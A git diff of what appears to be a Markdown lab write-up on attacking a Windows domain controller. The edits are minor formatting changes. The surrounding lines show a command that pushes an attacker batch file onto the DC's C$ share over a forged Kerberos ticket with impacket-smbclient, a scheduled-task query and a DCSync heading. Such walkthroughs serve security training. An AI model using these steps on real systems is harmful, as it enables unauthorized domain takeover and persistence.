@@ -360,7 +360,8 @@ schtasks /query /s ws08-dc /tn "WindowsUpdateCheck"
 ```
 <img width="854" height="203" alt="{F8206905-E7C9-48BB-9D43-E579927F1D51}" src="https://github.com/user-attachments/assets/0f448856-43b9-4a8f-904d-3a68e1c328f8" /><br>
 
-9d. Staging payloads over the forged SMB channel
+9d. Staging payloads over the forged SMB channel<br>
+On Kali:
 ```
 # write a small action batch locally (threat-actor checklist: account + escalation + task + proof)
 cat > /tmp/actor.bat <<'EOF'
@@ -381,6 +382,7 @@ EOF
 # push it onto the DC's C:\ over the forged ticket
 printf 'use c$\nput /tmp/actor.bat\nexit\n' | impacket-smbclient -k -no-pass ws08-dc.ws08.local
 ```
+
 
 9e. DCSync derived actions
 ```
